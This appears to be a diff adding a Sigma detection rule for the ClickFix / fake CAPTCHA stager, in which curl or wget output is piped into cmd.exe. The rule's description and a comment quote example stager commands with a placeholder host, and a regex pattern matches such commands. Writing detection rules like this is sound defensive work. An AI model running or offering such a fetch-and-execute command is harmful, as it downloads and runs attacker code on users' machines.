@@ -1,0 +1,33 @@
+title: Potential ClickFix Payload Fetch Via Curl Piped To Cmd
+id: 91b1faa4-0bde-4902-91ad-14dfa57b4d6b
+status: experimental
+description: |
+    Detects a cmd.exe command line in which the output of curl or wget is piped straight into another cmd instance, so the downloaded batch commands run without ever being written to disk.
+    This is the stager that ClickFix / fake CAPTCHA pages copy to the victim's clipboard, for example the KongTuke command 'cmd.exe /c start "" /min cmd /k "curl http://<ip>/a | cmd && exit"'.
+references:
+    - https://malware-traffic-analysis.net/2026/01/08/index.html
+    - https://www.hendryadrian.com/kongtuke-clickfix-loader-campaign/
+    - https://offensys.com/blog/detecting-clickfix-move-from-win-r-to-win-x
+author: Anthony Hansen
+date: 2026-12-08
+tags:
+    - attack.execution
+    - attack.t1059.003
+    - attack.t1204.004
+    - attack.command-and-control
+    - attack.t1105
+logsource:
+    category: process_creation
+    product: windows
+detection:
+    selection_img:
+        - Image|endswith: '\cmd.exe'
+        - OriginalFileName: 'Cmd.Exe'
+    selection_cli:
+        # The pipe is part of the command line of the cmd.exe that runs it, e.g. cmd /k "curl http://1.2.3.4/a | cmd && exit"
+        CommandLine|re: '(?i)\b(curl|wget)(\.exe)?\s[^|]{1,500}\|\s*"?(%comspec%|cmd)(\.exe)?\b'
+    condition: all of selection_*
+falsepositives:
+    - Unlikely
+level: high
+regression_tests_path: regression_data/rules/windows/process_creation/proc_creation_win_cmd_clickfix_curl_piped_to_cmd/info.yml
